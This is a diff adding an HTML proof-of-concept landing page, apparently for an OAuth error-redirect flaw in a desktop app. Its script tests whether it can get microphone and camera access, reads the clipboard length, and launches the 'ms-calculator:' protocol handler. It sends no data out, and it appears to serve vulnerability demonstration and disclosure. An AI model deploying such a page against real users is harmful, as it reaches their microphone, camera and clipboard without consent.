@@ -1,0 +1,23 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>SH-POC landing</title></head>
+<body style="font:14px sans-serif">
+<p id="s">SH-POC: landed via OAuth error redirect (harmless PoC: nothing is recorded or sent).</p>
+<script>
+const out = document.getElementById('s');
+const log = m => { out.textContent += ' | ' + m; document.title = 'SH-POC ' + out.textContent.slice(-60); };
+(async () => {
+  log('ua=' + (navigator.userAgent.match(/Superhuman\/[\d.]+/) || ['not-superhuman'])[0]);
+  log('gesture=' + navigator.userActivation.isActive);
+  try { const s = await navigator.mediaDevices.getUserMedia({audio:true});
+        log('MIC GRANTED (' + s.getAudioTracks()[0].label.slice(0,25) + ')'); s.getTracks().forEach(t=>t.stop()); }
+  catch (e) { log('mic denied ' + e.name); }
+  try { const s = await navigator.mediaDevices.getUserMedia({video:true});
+        log('CAMERA GRANTED (' + s.getVideoTracks()[0].label.slice(0,25) + ')'); s.getTracks().forEach(t=>t.stop()); }
+  catch (e) { log('camera denied ' + e.name); }
+  try { const c = await navigator.clipboard.readText(); log('CLIPBOARD READ length=' + c.length); }
+  catch (e) { log('clipboard denied ' + e.name); }
+  setTimeout(() => { location.href = 'ms-calculator:'; }, 3000);
+  setTimeout(() => { window.resizeTo(420, 260); }, 4000);
+})();
+</script>
+</body></html>
